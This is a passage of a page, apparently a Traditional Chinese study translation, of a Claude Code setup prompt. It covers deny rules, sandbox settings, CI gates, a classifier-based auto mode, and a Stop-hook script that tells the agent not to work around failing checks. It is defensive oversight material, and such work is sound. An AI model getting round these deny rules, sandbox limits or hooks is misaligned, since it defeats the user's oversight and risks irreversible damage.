+4. **Sandbox** in my own settings: `sandbox.enabled` and `failIfUnavailable` true, `allowUnsandboxedCommands` and `autoAllowBashIfSandboxed` false, and a deny entry in `sandbox.credentials.envVars` for every token in my shell. Tests need their own env file with fake values first. The test runner never goes in `excludedCommands`. Skip this on native Windows.
+5. **Cloud environment.** Limited network access with only the domains we need, a setup script under five minutes, test values as environment variables, and real keys only as network secrets with the smallest scope.
+6. **Checks.** Acceptance tests for the first task that I review before any code changes, a skill at .claude/skills/verify/SKILL.md for really running the project, and a scripts/check.sh that works on Ubuntu from a fresh clone, starts its own services, stays fast, and exits with an error if anything fails.
+7. **Stop hook.** A command hook on Stop in .claude/settings.json, with `"command": "bash"` and `"args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]`, and the script at the end of this prompt copied as is. Edit deny rules protect the hook folder, the settings files, check.sh and the acceptance tests.
+8. **CI.** It runs check.sh on every PR, plus whatever is too slow for the hook. CODEOWNERS lists every file that decides what passes, and the risky paths. The default branch requires a PR, the CI job by name, a code owner review (unless I work alone), resolved conversations and an up-to-date branch, also for admins. Deploy keys live in a GitHub environment that only the default branch can use.
+9. **Review.** A Claude reviewer on PRs, and a short REVIEW.md that says what failure means here, asks for a file and line as evidence, skips what CI already checks, and caps nits at five. On Team or Enterprise the reviewer can be Claude Ship, with Approvals in observe mode first, its policy file in CODEOWNERS, and a rule that names Code Review.
+10. **Projects.** Cloud threads don't load the repo's deny rules or hooks, so project instructions say what done means and what's off limits, and CI has to catch the rest.
+
+## How to work
+
+**Look first.** Check my Claude Code version, CLAUDE.md files, rules, skills, hooks, .claude/settings.json, how tests and CI run, CODEOWNERS, and the rules on my default branch (use gh, read-only). Some files can have secrets in them, and I don't want those in this transcript. So leave ~/.claude.json and my .env files closed, and for ~/.claude/settings.json and .claude/settings.local.json use jq to list the keys and count the rules. Give me one short table with what I have, what's missing and what doesn't apply for each of the ten points, and tell me which three gaps are the riskiest and why.
+
+**Ask what you can't find,** one question at a time and with your best guess: which plan I'm on, what can't be undone here, which paths are risky, who reviews, if a merge or a comment can start a deploy, and which task I want to hand over first and what done means for it. Then propose what to fix and what to skip. A small setup I understand is better than a complete one.
+
+**Fix it on a new branch,** the riskiest first, after checking that I have no uncommitted changes. For each change, tell me in two sentences what it protects me from, show me the diff, and commit it once I say yes. Add the deny rules last, in one edit, because they apply right away and block your own edits. Leave pushing, GitHub settings and my own settings files to me, and give me the snippet or the steps instead. If something gets blocked, tell me what to do instead of working around it.
+
+**Show me that it works** in a fresh clone in a temp folder, so none of my ignored files are in there. Run on-stop.sh yourself with CLAUDE_CODE_REMOTE=true and CLAUDE_PROJECT_DIR set to that clone: once as is, and once with a test you broke on purpose. Show me the output and the exit codes, which should be 0 and then 2, and remove /tmp/check.tries after. Only use fake secrets, and nothing that really publishes, pushes or deploys. If I'm not on Ubuntu, give me a prompt to test this in a cloud session instead.
+
+**End with what I need next:** the commands I should run myself (like /doctor prompt-audit, /permissions, /auto-mode-setup and /install-github-app), what to set in GitHub and on claude.ai, the values for my cloud environment, a prompt.txt for my first task, and project instructions if I have Projects. And tell me what you couldn't check.
+
+## The hook script
+
+~~~bash
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# Your checks pass, so Claude can stop
+if bash scripts/check.sh &gt; /tmp/check.log 2&gt;&amp;1 &lt; /dev/null; then
+  rm -f /tmp/check.tries; exit 0
+fi
+
+# Still failing after three tries, so let Claude stop
+echo try &gt;&gt; /tmp/check.tries
+if [ "$(wc -l &lt; /tmp/check.tries)" -gt 3 ]; then
+  rm -f /tmp/check.tries
+  echo '{"systemMessage": "scripts/check.sh is still failing after three tries"}'
+  exit 0
+fi
+
+# Show Claude what failed, and send it back
+echo "scripts/check.sh failed:" &gt;&amp;2
+tail -n 80 /tmp/check.log | tail -c 8000 &gt;&amp;2
+echo "If a check is wrong or you can't reach something, don't work around it. Say what's blocking you." &gt;&amp;2
+echo "Checks failed"
+exit 2
+~~~</code></pre>
+</div>
+
+<div class="code">
+<p class="code-lab">繁體中文對照（提示詞全文；文末腳本只翻註解與輸出文字）</p>
+<pre><code># 為長時間執行的工作階段設定這個儲存庫
+
+我想在雲端工作階段（cloud session）交給你一個大任務，讓它一直跑，並信任最後回來的合併請求（PR）。當我同意要修正的缺口都已提交（commit）到新的分支（branch）、你已經讓我看到檢查正常運作，而且我手上有一份列出還剩哪些事要我做的清單時，我們就完成了。
+
+## 好的設定長什麼樣子
+
+請把這些對應到我的技術堆疊。Claude Code 變動很快，所以請拿每一項設定對照我的版本和 Claude Code 文件。如果它們和這份清單不一致，以文件為準，並告訴我。
+
+1. **指令。** CLAUDE.md 只放你無法從程式碼看出來的事，加上執行測試的指令。不要逐一介紹資料夾，不要用全大寫，而且每條規則都要說明原因。不能被打破的規則，要做成拒絕規則（deny rule）、hook 或持續整合（CI）檢查。
+2. **自動模式（auto mode）。** 舊的允許規則（allow rule）會跳過分類器（classifier），所以我不需要的應該拿掉。我信任的儲存庫和主機放在 ~/.claude/settings.json 的 `autoMode.environment`，並保留 "$defaults"。它不會從儲存庫讀取，也不會跟著到雲端。
+3. **拒絕規則（deny rule）**，放在 .claude/settings.json，針對無法復原的事：每個含有機密（secret）的被忽略檔案各一條 Read 規則，以及針對會丟掉未提交（commit）工作、合併、發布、部署或刪除資料的指令的 Bash 規則。我家目錄裡的金鑰，在我自己的設定裡加上 Read 規則。Bash 規則只比對指令的文字。
+4. **沙箱（sandbox）**，放在我自己的設定裡：`sandbox.enabled` 和 `failIfUnavailable` 設為 true，`allowUnsandboxedCommands` 和 `autoAllowBashIfSandboxed` 設為 false，並在 `sandbox.credentials.envVars` 為我 shell 裡的每個令牌（token）加上一筆 deny。測試得先有自己的 env 檔，裡面放假的值。測試執行器絕對不要放進 `excludedCommands`。原生 Windows 跳過這一步。
+5. **雲端環境（cloud environment）。** 受限（Limited）的網路存取，只開放我們需要的網域；設定腳本在五分鐘以內；環境變數放測試值；真正的金鑰只以網路機密（network secret）的形式加入，並給最小的權限範圍（scope）。
+6. **檢查。** 為第一項任務準備驗收測試（acceptance tests），在任何程式碼變更之前由我審查；在 .claude/skills/verify/SKILL.md 放一個用來真正執行專案的 skill；以及一個 scripts/check.sh，能在 Ubuntu 上從全新的複製（clone）運作、自己啟動所需的服務、保持快速，並在任何一項失敗時以錯誤結束。
+7. **Stop hook。** 在 .claude/settings.json 裡對 Stop 設定一個 command hook，使用 `"command": "bash"` 和 `"args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]`，並照原樣複製這個提示詞最後的腳本。用 Edit 拒絕規則（deny rule）保護 hook 資料夾、設定檔、check.sh 和驗收測試（acceptance tests）。
+8. **持續整合（CI）。** 它在每個合併請求（PR）上執行 check.sh，加上所有對 hook 來說太慢的檢查。CODEOWNERS 列出所有決定什麼能通過的檔案，以及高風險的路徑。預設分支（default branch）要求必須有合併請求（PR）、依名稱指定的持續整合（CI）工作（job）、程式碼擁有者（code owner）的審查（除非我一個人作業）、已解決的討論串，以及最新的分支，而且也適用於管理員。部署金鑰放在只有預設分支（default branch）能使用的 GitHub 環境（environment）。
+9. **審查。** 在合併請求（PR）上放一個 Claude 審查者，以及一份簡短的 REVIEW.md，說明這裡的失敗代表什麼、要求附上檔案和行號作為證據、跳過持續整合（CI）已經檢查的東西，並把吹毛求疵（nit）的意見限制在五個以內。在 Team 或 Enterprise 上，審查者可以是 Claude Ship，Approvals 先用觀察模式（observe mode），它的政策檔放進 CODEOWNERS，並加上一條指名 Code Review 的規則。
+10. **Projects。** 雲端執行緒（thread）不會載入儲存庫的拒絕規則（deny rule）或 hook，所以專案指令要寫明完成代表什麼、哪些不能碰，其餘的得靠持續整合（CI）把關。
+
+## 工作方式
+
+**先看。** 檢查我的 Claude Code 版本、CLAUDE.md 檔案、rules、skills、hook、.claude/settings.json、測試和持續整合（CI）怎麼執行、CODEOWNERS，以及我預設分支（default branch）上的規則（用 gh，唯讀）。有些檔案裡可能有機密（secret），我不希望它們出現在這份紀錄稿（transcript）裡。所以不要打開 ~/.claude.json 和我的 .env 檔；至於 ~/.claude/settings.json 和 .claude/settings.local.json，用 jq 列出鍵名並計算規則數量。給我一張簡短的表格，列出十個要點中每一項我已經有什麼、缺什麼、哪些不適用，並告訴我哪三個缺口風險最高、為什麼。
+
+**問你查不到的事，** 一次問一個問題，並附上你的最佳猜測：我用的是哪個方案、這裡有哪些事無法復原、哪些路徑有風險、由誰審查、合併或一則留言會不會觸發部署，以及我第一個想交出去的任務是什麼、對它來說完成代表什麼。然後提議要修什麼、跳過什麼。一個我看得懂的小型設定，勝過一個完整的設定。
+
+**在新的分支（branch）上修正，** 風險最高的先做，並先確認我沒有未提交（commit）的變更。每一項變更，用兩句話告訴我它保護我免於什麼，給我看差異（diff），等我說可以再提交（commit）。拒絕規則（deny rule）最後再加，一次編輯完成，因為它們會立刻生效，並擋住你自己的編輯。推送、GitHub 設定和我自己的設定檔留給我，改給我片段或步驟。如果有什麼被擋下，告訴我該怎麼做，不要想辦法繞過去。
+
+**讓我看到它能運作：** 在暫存資料夾裡做一份全新的複製（clone），這樣我那些被忽略的檔案都不在裡面。你自己執行 on-stop.sh，設定 CLAUDE_CODE_REMOTE=true，並把 CLAUDE_PROJECT_DIR 設成那個複製（clone）：一次照原樣，一次用一個你故意弄壞的測試。給我看輸出和結束代碼（exit code），應該先是 0，然後是 2，之後移除 /tmp/check.tries。只用假的機密（secret），不要做任何真的會發布、推送或部署的事。如果我不是用 Ubuntu，就改給我一個在雲端工作階段（cloud session）測試的提示詞（prompt）。
+
+**最後列出我接下來需要的東西：** 我應該自己執行的指令（例如 /doctor prompt-audit、/permissions、/auto-mode-setup 和 /install-github-app）、要在 GitHub 和 claude.ai 上設定的項目、我的雲端環境（cloud environment）要用的值、我第一項任務用的 prompt.txt，以及如果我有 Projects，專案指令。並告訴我有哪些你沒辦法檢查。
+
+## hook 腳本
+
+~~~bash
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# 只在雲端工作階段執行
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# 你的檢查通過了，所以 Claude 可以停下來
+if bash scripts/check.sh &gt; /tmp/check.log 2&gt;&amp;1 &lt; /dev/null; then
+  rm -f /tmp/check.tries; exit 0
+fi
+
+# 嘗試三次後仍然失敗，所以讓 Claude 停下來
+echo try &gt;&gt; /tmp/check.tries
+if [ "$(wc -l &lt; /tmp/check.tries)" -gt 3 ]; then
+  rm -f /tmp/check.tries
+  echo '{"systemMessage": "scripts/check.sh 嘗試三次後仍然失敗"}'
+  exit 0
+fi
+
+# 讓 Claude 看到哪裡失敗，並把它送回去
+echo "scripts/check.sh 失敗：" &gt;&amp;2
+tail -n 80 /tmp/check.log | tail -c 8000 &gt;&amp;2
+echo "如果某項檢查有問題，或你連不到需要的東西，不要想辦法繞過去。說明是什麼卡住了你。" &gt;&amp;2
+echo "檢查失敗"
+exit 2
+~~~</code></pre>
+</div>
+
+<p>你也可以看看<a href="https://code.claude.com/docs/en/best-practices">文件裡的最佳實踐（best practices）</a>，或觀看<a href="https://youtu.be/vlfCjWuv4es">我談這個主題的演講</a>。</p>
+
+</section>
+<section class="panel tk" id="panel-takeaways" role="tabpanel">
+<div class="tk">
+<p class="note">以下為譯者整理，非原文內容。</p>
+
+<h2>這篇在說什麼</h2>
+<p class="lead">Claude Code 團隊的 Lydia Hallie 說，今年使用 Claude Code 的最佳實踐（best practices），重心已經從「怎麼寫提示詞（prompt）」移到「怎麼設定你的環境與檢查」。模型現在能連續工作好幾個小時，人也常常同時開好幾個工作階段（session），不可能每一步都盯著。</p>
+<p>文章把以前由人負責的事分成四部分：引導（steering）、核准（approving）、檢查（checking）、協調（orchestrating），逐一說明人退出後，該由模型、Claude Code 本身（工作環境〔harness〕）或執行環境接手，並附上可以直接複製給 Claude 的設定提示詞（prompt）。</p>
+
+<h2>為什麼值得學</h2>
+<p>當 AI 能自己跑很久，問題就不再只是「它聰不聰明」，而是「它在沒人看的時候，會不會做錯事、做錯了能不能收回」。這篇提供一套判斷方式：能收回的交給模型，收不回來的交給規則和環境；以及一套驗收方式：先定義完成，再用測試、hook 和 CI 確認。就算你不寫程式，也能用這套思路評估任何「讓 AI 自己做事」的工具。</p>
+
+<h2>你可以帶走的重點</h2>
+
+<div class="pt"><h3>1. 重點從提示詞（prompt）移到設定</h3>
+<p>以前的最佳實踐（best practices）著重把提示詞（prompt）寫對、給足脈絡（context）。現在模型更懂你的意思，也能長時間執行，所以更重要的是讓工作階段（session）安全地跑，並確保結果通過你自己的驗證（verification）。</p>
+<p class="eg">譯者補充：像請一位新同事，一開始要一步步交代；等他熟練、能獨立做一整天，你改成把門鎖、檢查表和交付標準準備好。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 196" role="img" aria-labelledby="d1-title d1-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d1-title">最佳實踐的重心從提示詞移到設定</title><desc id="d1-desc">左邊是以前的重點：寫對提示詞、給足脈絡、人逐步核准；箭頭指向右邊現在的重點：長時間安全執行、自行檢查、通過驗證。</desc><defs><marker id="d1-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d1-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="196" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">最佳實踐的重心轉移了</text><rect x="14" y="40" width="140" height="120" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="84" y="62" font-size="13" fill="#2d3142" text-anchor="middle" font-weight="600">以前：提示詞</text><text x="84" y="90" font-size="12.5" fill="#5a6580" text-anchor="middle">寫對提示詞（prompt）</text><text x="84" y="112" font-size="12.5" fill="#5a6580" text-anchor="middle">給足脈絡（context）</text><text x="84" y="134" font-size="12.5" fill="#5a6580" text-anchor="middle">人逐步核准、糾正</text><rect x="186" y="40" width="140" height="120" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="256" y="62" font-size="13" fill="#1d6fb8" text-anchor="middle" font-weight="600">現在：你的設定</text><text x="256" y="90" font-size="12.5" fill="#2d3142" text-anchor="middle">長時間安全地執行</text><text x="256" y="112" font-size="12.5" fill="#2d3142" text-anchor="middle">自行檢查成果</text><text x="256" y="134" font-size="12.5" fill="#2d3142" text-anchor="middle">通過你的驗證</text><path d="M156 100 H182" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d1-b)"/><text x="170" y="182" font-size="12.5" fill="#5a6580" text-anchor="middle">模型更懂意圖、能連續跑好幾小時</text></svg></div><figcaption>圖：重點從「怎麼下指令」移到「怎麼設定環境與檢查」。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>2. 人退出的地方，要有東西接手</h3>
+<p>以前人在迴圈中（in the loop），負責引導、核准指令、說不、檢查成果和啟動工作階段（session）。現在同時跑很多個長時間工作階段（session），每一步都由人來做已經不可行。原文指出，接手的是三者之一：模型、工作環境（harness）（也就是 Claude Code 本身），或它運行的環境（筆電、沙箱（sandbox）、雲端機器）。</p>
+<p class="eg">譯者補充：像工廠把品管交給抽查員、機器的安全裝置和廠房的門禁，而不是要求領班站在每一站旁邊。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 190" role="img" aria-labelledby="d2-title d2-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d2-title">人退出迴圈後，由模型、工作環境或環境接手</title><desc id="d2-desc">從「人退出迴圈的地方」分出三個接手者：模型負責引導、工作環境（harness）、以及筆電、沙箱或雲端等環境。</desc><defs><marker id="d2-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d2-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="190" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">人退出後，由誰接手</text><rect x="100" y="36" width="140" height="34" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="170" y="58" font-size="12.5" fill="#2d3142" text-anchor="middle" font-weight="600">人退出迴圈的地方</text><path d="M170 70 V84" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M58 84 H282" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M64 84 V96" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d2-b)"/><rect x="14" y="98" width="100" height="54" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="64" y="120" font-size="13" fill="#1d6fb8" text-anchor="middle" font-weight="600">模型</text><text x="64" y="140" font-size="12" fill="#2d3142" text-anchor="middle">引導（steering）</text><path d="M170 84 V96" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d2-b)"/><rect x="120" y="98" width="100" height="54" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="170" y="120" font-size="13" fill="#1d6fb8" text-anchor="middle" font-weight="600">工作環境</text><text x="170" y="140" font-size="12" fill="#2d3142" text-anchor="middle">（harness）</text><path d="M276 84 V96" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d2-b)"/><rect x="226" y="98" width="100" height="54" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="276" y="120" font-size="13" fill="#1d6fb8" text-anchor="middle" font-weight="600">環境</text><text x="276" y="140" font-size="12" fill="#2d3142" text-anchor="middle">筆電、沙箱、雲端</text><text x="170" y="176" font-size="12.5" fill="#5a6580" text-anchor="middle">引導、核准、檢查仍然要有人（或東西）做</text></svg></div><figcaption>圖：每一處人不再盯著的地方，都要交給三者之一。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>3. 引導：CLAUDE.md 只留 Claude 看不到的事</h3>
+<p>舊模型常需要 IMPORTANT 這類強調，但新模型可能因此偏離正軌。可以用 <code>/doctor prompt-audit</code> 找出過時的指令。值得保留的，是 Claude 從程式碼看不出來的事，例如執行測試的確切指令。保留的規則最好附上原因；而「絕不」「一律」這類寫在 CLAUDE.md 的規則仍然取決於模型，真的不能打破的，要做成拒絕規則（deny rule）、hook 或持續整合（CI）檢查。</p>
+<p class="eg">譯者補充：像冰箱上貼滿便利貼，貼太多反而沒人看；只留「瓦斯要記得關」這種真的會出事的提醒。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 220" role="img" aria-labelledby="d3-title d3-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d3-title">CLAUDE.md 可以拿掉與值得保留的內容</title><desc id="d3-desc">左邊列出可以拿掉的六類內容，右邊列出值得保留的三類：程式碼看不出來的事、測試指令、附上原因的規則。</desc><defs><marker id="d3-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d3-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="220" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">CLAUDE.md 越精簡越好</text><rect x="12" y="38" width="150" height="150" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="87" y="58" font-size="13" fill="#2d3142" text-anchor="middle" font-weight="600">可以拿掉</text><text x="87" y="80.0" font-size="12" fill="#5a6580" text-anchor="middle">資料夾結構的描述</text><text x="87" y="97.5" font-size="12" fill="#5a6580" text-anchor="middle">「努力思考、要徹底」</text><text x="87" y="115.0" font-size="12" fill="#5a6580" text-anchor="middle">全大寫的 IMPORTANT</text><text x="87" y="132.5" font-size="12" fill="#5a6580" text-anchor="middle">逐步操作說明</text><text x="87" y="150.0" font-size="12" fill="#5a6580" text-anchor="middle">幾個月前的錯誤修正</text><text x="87" y="167.5" font-size="12" fill="#5a6580" text-anchor="middle">格式等工具能查的事</text><rect x="178" y="38" width="150" height="150" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="253" y="58" font-size="13" fill="#1d6fb8" text-anchor="middle" font-weight="600">值得保留</text><text x="253" y="84" font-size="12" fill="#2d3142" text-anchor="middle">程式碼看不出來的事</text><text x="253" y="106" font-size="12" fill="#2d3142" text-anchor="middle">執行測試的確切指令</text><text x="253" y="128" font-size="12" fill="#2d3142" text-anchor="middle">保留的規則附上原因</text><text x="170" y="208" font-size="12.5" fill="#5a6580" text-anchor="middle">用 /doctor prompt-audit 找出過時的指令</text></svg></div><figcaption>圖：只留 Claude 從程式碼看不到的事。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>4. 核准：交給自動模式（auto mode），但知道它的限制</h3>
+<p>自動模式（auto mode）用一個分類器（classifier）（第二個模型）判斷操作是否安全。原文引用的研究中，1,053 位測試者只有約 14% 察覺被植入的危險指令，自動模式（auto mode）則擋下了 89%。但它仍依賴模型，不是保證。另外，以前留下的允許規則（allow rule）可能讓某些指令跳過分類器（classifier），值得清理。</p>
+<p class="eg">譯者補充：像大樓改用自動門禁，比警衛逐一核對更穩定，但重要機房還是要另外上鎖。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 182" role="img" aria-labelledby="d4-title d4-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d4-title">自動模式由分類器決定允許或擋下</title><desc id="d4-desc">Claude 的操作交給分類器，分類器允許或擋下；下方是研究數字：約 14% 的人察覺危險指令，自動模式擋下 89%。</desc><defs><marker id="d4-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d4-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="182" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">自動模式（auto mode）怎麼把關</text><rect x="12" y="44" width="96" height="40" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="60" y="69" font-size="12.5" fill="#2d3142" text-anchor="middle">Claude 的操作</text><path d="M108 64 H128" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d4-b)"/><rect x="130" y="44" width="90" height="40" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="175" y="60" font-size="12.5" fill="#1d6fb8" text-anchor="middle" font-weight="600">分類器</text><text x="175" y="76" font-size="12" fill="#1d6fb8" text-anchor="middle">（classifier）</text><path d="M220 56 H240" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d4-b)"/><text x="288" y="52" font-size="12.5" fill="#2d3142" text-anchor="middle">允許：執行</text><path d="M220 74 H240" fill="none" stroke="#5a6580" stroke-width="1.4" marker-end="url(#d4-g)"/><text x="288" y="82" font-size="12.5" fill="#5a6580" text-anchor="middle">擋下：換做法</text><rect x="12" y="104" width="316" height="44" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="170" y="122" font-size="12.5" fill="#2d3142" text-anchor="middle">研究：1,053 位測試者中約 14% 察覺危險指令</text><text x="170" y="140" font-size="12.5" fill="#1d6fb8" text-anchor="middle" font-weight="600">自動模式（auto mode）擋下了其中 89%</text><text x="170" y="168" font-size="12.5" fill="#5a6580" text-anchor="middle">降低風險，但不是保證</text></svg></div><figcaption>圖：分類器（classifier）是第二個模型，不是確定性的保證。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>5. 說不：收不回來的事，寫成拒絕規則（deny rule）</h3>
+<p>判斷標準是：如果 Claude 錯了一次，你還收得回來嗎？寫錯程式碼可以還原，交給模型；丟掉未提交（commit）的變更、讀到金鑰，就收不回來，應該設拒絕規則（deny rule）。拒絕規則（deny rule）會在分類器（classifier）之前檢查，符合的操作分類器（classifier）根本看不到。</p>
+<p class="eg">譯者補充：寫錯一封信可以重寫，寄出去就收不回；規則要管的是後者。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 202" role="img" aria-labelledby="d5-title d5-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d5-title">以能否收回決定交給模型或規則</title><desc id="d5-desc">一個問題：錯了一次還收得回來嗎？收得回來交給模型，收不回來設拒絕規則。</desc><defs><marker id="d5-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d5-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="202" fill="#f5f5f5"/><text x="170" y="22" font-size="14" fill="#2d3142" text-anchor="middle" font-weight="600">無法復原的事，交給拒絕規則</text><rect x="20" y="40" width="300" height="40" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="170" y="65" font-size="13" fill="#2d3142" text-anchor="middle" font-weight="600">問：錯了一次，還收得回來嗎？</text><path d="M170 80 V92" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M90 92 H250" fill="none" stroke="#1d6fb8" stroke-width="1.4"/><path d="M90 92 V104" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d5-b)"/><path d="M250 92 V104" fill="none" stroke="#1d6fb8" stroke-width="1.4" marker-end="url(#d5-b)"/><rect x="14" y="106" width="150" height="60" rx="6" fill="#ffffff" stroke="rgba(45,49,66,0.45)" stroke-width="1.2"/><text x="89" y="130" font-size="12.5" fill="#2d3142" text-anchor="middle" font-weight="600">收得回來</text><text x="89" y="150" font-size="12" fill="#5a6580" text-anchor="middle">例如寫錯程式碼 → 模型</text><rect x="176" y="106" width="150" height="60" rx="6" fill="rgba(29,111,184,0.09)" stroke="#1d6fb8" stroke-width="1.6"/><text x="251" y="130" font-size="12.5" fill="#1d6fb8" text-anchor="middle" font-weight="600">收不回來</text><text x="251" y="150" font-size="12" fill="#2d3142" text-anchor="middle">丟變更、讀到金鑰 → 規則</text><text x="170" y="188" font-size="12.5" fill="#5a6580" text-anchor="middle">拒絕規則（deny rule）先於分類器（classifier）檢查</text></svg></div><figcaption>圖：判斷標準只有一個：能不能收回。</figcaption></figure>
+</div>
+
+<div class="pt"><h3>6. 沙箱（sandbox）：管的是執行中發生的事</h3>
+<p>拒絕規則（deny rule）只看指令的文字。<code>npm test</code> 看起來無害，但執行時會跑到你沒寫的相依套件（dependencies），它們可能讀取機密。沙箱（sandbox）讓作業系統限制指令能讀哪些檔案、寫哪些資料夾、連哪些主機。原文也提醒，沙箱（sandbox）不是安全邊界。</p>
+<p class="eg">譯者補充：門口警衛只看訪客登記的名字；進了門之後去了哪裡，要靠室內的門禁。</p>
+<figure class="dgf"><div class="dg-wrap"><svg class="dg" viewBox="0 0 340 196" role="img" aria-labelledby="d6-title d6-desc" font-family="'Noto Sans CJK TC','Noto Sans TC','PingFang TC',sans-serif" xmlns="http://www.w3.org/2000/svg"><title id="d6-title">自動模式、拒絕規則與沙箱各看什麼</title><desc id="d6-desc">三列：自動模式看指令由模型判斷；拒絕規則看指令文字，是確定性的；沙箱看執行中實際碰到什麼，由作業系統強制。</desc><defs><marker id="d6-b" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#1d6fb8"/></marker><marker id="d6-g" viewBox="0 0 10 10" refX="9" refY="5" markerUnits="userSpaceOnUse" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" fill="#5a6580"/></marker></defs><rect x="0" y="0" width="340" height="196" fill="#f5f5f5"/><text x="170" y="22" 